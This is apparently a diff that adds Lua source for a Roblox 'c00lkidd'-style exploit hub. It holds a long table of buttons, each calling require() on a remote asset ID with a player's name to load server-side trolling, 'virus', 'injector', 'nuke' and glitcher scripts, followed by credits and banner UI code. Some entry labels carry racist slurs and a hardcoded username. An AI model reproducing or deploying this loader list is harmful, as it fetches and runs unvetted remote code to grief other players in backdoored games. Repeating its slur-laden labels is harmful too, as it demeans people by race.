+	{"Redone Ultraskidded Lord", 'require(7781347277)("urnamehere")'},
+	{"Descensionist", 'require(8065511782)("urnamehere")'},
+	{"Over powered tool pack", 'require(6740182305):myfirstscriptthatcankilllol("urnamehere")'},
+	{"Anti Logger V10", 'require(7819171999).antilgr()'},
+	{"Antiskid V10", 'require(6735691273).BetaAntiSkid()'},
+	{"Anti V13", 'require(7628024907).LoadAdmin("urnamehere")'},
+	{"NekoHub", 'require(0x20c40e721):NekoHub("urnamehere")'},
+	{"ConstraintTools", 'require(7518778955).ConstraintTools("urnamehere")'},
+	{"enableWeapons", 'require(6795333966).enableWeapons("urnamehere")'},
+	{"nekogui", 'require(7207263079).nekogui("urnamehere")'},
+	{"Scrambles Hub", 'require(5133347890).scrambles("urnamehere")'},
+	{"load", 'require(6460913193).load("urnamehere")'},
+	{"ToolPack_Gui", 'require(6953710832):ToolPack_Gui_by_Sans_Gboard("urnamehere")'},
+	{"Glitchhub Premium", 'require(5487274946).GLITCHED("urnamehere")'},
+	{"Hexine Gui", 'require(5419240318).PraiseSkidGod("urnamehere")'},
+	{"Reverse Time", 'require(6525681614).reverser("urnamehere")'},
+	{"Guns", 'require(7507987223)("urnamehere","Guns")'},
+	{"load", 'require(7960756691).load("urnamehere")'},
+	{"Operation Noob", 'require(6269838898).load("urnamehere")'},
+	{"Siren Head", 'require(5239955586).Dark("urnamehere")'},
+	{"load", 'require(4105428725).load("urnamehere")'},
+	{"false", 'require(5193737424)("urnamehere",false)'},
+	{"CHATHAX", 'require(5564800243).fehax("urnamehere")'},
+	{"load", 'require(5127730212)("urnamehere")'},
+	{"Undetected Hub V2", 'require(5673170715).Leak("urnamehere")'},
+	{"Hentai", 'require(6847914535).Hentai("urnamehere")'},
+	{"load", 'require(4745872847).load("urnamehere")'},
+	{"load", 'require(6569468935).load("urnamehere")'},
+	{"load", 'require(6342893088).load("urnamehere")'},
+	{"fuc", 'require(2505714651).furn("urnamehere","Victm")'},
+	{"Anonymous UTG", 'require(4824650327).Best("urnamehere")'},
+	{"adrian trolling gui", 'require(4744981474).adrian("urnamehere")'},
+	{"naughty n word ss", 'require(4772620524):nig("nicholast013")'},
+	{"Road Roller da", 'require(4581300009).xd("nicholast013")'},
+	{"Ultimate Trolling SS", 'require(4763495676):Fire("urnamehere")'},
+	{"Black SS", 'require(4761634134):Fire("urnamehere")'},
+	{"UNDERS utg", 'require(4276916304):Fire("urnamehere")'},
+	{"Black man's GUI", 'require(4746910205):UTG("urnamehere")'},
+	{"Utg v3", 'require(4675430277).Lmao("urnamehere")'},
+	{"Nuke", 'require(4530627975):Fire("urnamehere")'},
+	{"Unleaked SS", 'require(4706570992).load("urnamehere")'},
+	{"Island life utg", 'require(4588615641):Fire("urnamehere")'},
+	{"Aureus hub", 'require(4679893299):Fire("urnamehere")'},
+	{"Drahazar", 'require(4528687560):LMAFO("yournamehere")'},
+	{"Many gui", 'require(4721164458).copy("urnamehere")'},
+	{"Bean GUI", 'require(4649145907).oCAG("urnamehere")'},
+	{"felipe in it", 'require(4798155942):Fire("urnamehere")'},
+	{"new utg", 'require(4798150799).Lmao("urnamehere")'},
+	{"Reality orb", 'require(4780399515).load("urnamehere")'},
+	{"Anonymous UTG", 'require(4817568691).Best("urnamehere")'},
+	{"robio viruses", 'require(4821018129).Virus("urnamehere")'},
+	{"ro bio injector", 'require(4821022303).Inject("urnamehere")'},
+	{"ruby utg", 'require(4748605382).new("urnamehere")'},
+	{"Infinte Glitcher", 'require(4722218391).load("urnamehere")'},
+	{"Interstekkar Glitcher", 'require(4722146433).load("urnamehere")'},
+	{"Cytus Glitcher", 'require(4721766508):GalaxyGlitcher("urnamehere")'},
+	{"Pixel Glitcher", 'require(4178465932).MPG("urnamehere")'},
+	{"Spectrum Glitcher", 'require(4721735759).load("urnamehere")'},
+	{"AOM Glitcher Edit", 'require(4721760220):yes("urnamehere")'},
+	{"Reality Glitcher", 'require(4721789462).noxd("urnamehere")'},
+	{"spectrum glitcher wokring", 'require(2844773931).load("urnamehere")'},
+	{"reality orb", 'require(4780399515).load("urnamehere")'},
+	{"axiom glitcher", 'require(4809720017).load("urnamehere")'},
+	{"apectrum", 'require(4809742472).load("urnamehere")'},
+	{"sapdm", 'require(4809749920).load("urnamehere")'},
+	{"load", 'require(4537142940).load("urnamehere")'}
+}
+
+for _, entry in ipairs(scriptList) do
+	createServerButton(entry[1], entry[2])
+end
+
+local visualsFrame = contentFrames["Visuals"]
+
+local creditsFrame = contentFrames["Credits"]
+
+local temId = 0
+task.spawn(function()
+	local success, id = pcall(function()
+		return Players:GetUserIdFromNameAsync("temc00lkidisklngnow")
+	end)
+	if success then temId = id end
+end)
+
+local credPic = Instance.new("ImageLabel")
+credPic.Size = UDim2.new(0, 100, 0, 100)
+credPic.Position = UDim2.new(0, 30, 0, 30)
+credPic.BackgroundColor3 = Color3.fromRGB(255, 0, 0)
+credPic.Image = "rbxthumb://type=AvatarHeadShot&id=" .. temId .. "&w=420&h=420"
+credPic.Parent = creditsFrame
+
+local credText = Instance.new("TextLabel")
+credText.Size = UDim2.new(0, 400, 0, 50)
+credText.Position = UDim2.new(0, 150, 0, 50)
+credText.BackgroundTransparency = 1
+credText.TextColor3 = Color3.fromRGB(255, 0, 0)
+credText.Font = Enum.Font.SourceSansBold
+credText.TextSize = 22
+credText.TextXAlignment = Enum.TextXAlignment.Left
+credText.Text = "made by c00lkiddiskingnow, Nexus, VvDravinvV and Bluududiskingnow"
+credText.Parent = creditsFrame
+
+for _, name in ipairs(tabs) do
+	createTab(name)
+end
+
+tabButtons[1].BackgroundColor3 = Color3.fromRGB(40, 0, 0)
+currentTab = tabButtons[1]
+
+spawn(function()
+	wait(0.5)
+	local notif = Instance.new("ScreenGui")
+	local label = Instance.new("TextLabel")
+	label.Size = UDim2.new(0, 400, 0, 60)
+	label.Position = UDim2.new(0.5, -200, 0, 10)
+	label.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	label.TextColor3 = Color3.fromRGB(255, 0, 0)
+	label.Font = Enum.Font.SourceSansBold
+	label.TextSize = 24
+	label.Text = "Project c00lkiddiskingnow ASCENDED"
+	label.Parent = notif
+	notif.Parent = PlayerGui
+
+	TweenService:Create(label, TweenInfo.new(2), {TextTransparency = 1}):Play()
+	wait(2)
+	notif:Destroy()
+end)
